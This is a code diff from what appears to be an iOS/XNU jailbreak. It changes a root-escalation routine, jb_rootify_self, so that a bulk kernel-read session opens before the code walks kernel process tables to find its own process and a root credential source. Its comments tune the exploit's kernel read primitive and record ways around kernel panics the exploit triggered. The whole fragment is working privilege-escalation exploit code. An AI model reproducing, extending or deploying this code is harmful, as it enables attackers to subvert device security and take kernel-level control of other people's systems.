@@ -947,13 +947,18 @@ int jb_rootify_self(jb_log_block_t logger)
      * earlier "constants absent from the kernel binary" conclusion was
      * wrong: the fmix32 constants live in XNU source, not machine code.
      * Fallback: the static allproc candidate table on sealed reads. */
-    /* The pid-hash walk runs on sealed reads: its targets are the kernel's
-     * own pid-hash state (the descriptor and the hash table) - a statistics
-     * window parked over either one lets the kernel's stats write corrupt
-     * proc_find for the whole system (the 082401 and 084432 panics).  The
-     * walk is three to five sealed reads (~30 s); the bulk session opens
-     * only afterwards for the serial list walk, whose windows are heap
-     * proc structs. */
+    /* The bulk session opens FIRST: every sealed read costs ~9 ANE loads
+     * (retarget + carrier + 6-lane restore) and ~12 reads exhaust half the
+     * ~450-load budget before the walk starts.  The bulk path costs 3-4
+     * loads per read.  The kernel-state targets (the pid-hash descriptor,
+     * the hash table, list heads) are protected by the fresh-tick freeze
+     * (refreshed before every copyout), which suppresses the statistics
+     * write path that corrupted them in the 082401/084432/223915 panics. */
+    if (krw_kread_bulk_session_begin() == KRWStatusOK) {
+        bulkSessionOpen = YES;
+    } else {
+        JBLog(logger, @"JB BULK session unavailable, falling back to sealed reads");
+    }
     uint64_t pidHashRoot = 0;
     status = JBFindSelfViaPidHash(info.kernelSlide, &selfProc,
                                   &pidHashRoot, logger);
@@ -965,14 +970,10 @@ int jb_rootify_self(jb_log_block_t logger)
         if (status == KRWStatusOK) {
             status = JBFindRootCredSource(allproc, &kernProc, logger);
         }
-    }
-    if (status == KRWStatusOK && !selfProc) {
-        if (krw_kread_bulk_session_begin() == KRWStatusOK) {
-            bulkSessionOpen = YES;
-        } else {
-            JBLog(logger, @"JB BULK session unavailable, falling back to sealed reads");
+        if (status == KRWStatusOK) {
+            status = JBFindSelfProc(allproc, &selfProc, bulkSessionOpen,
+                                    logger);
         }
-        status = JBFindSelfProc(allproc, &selfProc, bulkSessionOpen, logger);
     }
     if (status == KRWStatusOK) {
         status = JBResolveObjects(selfProc, &procRO, &task, &map, &pmap,
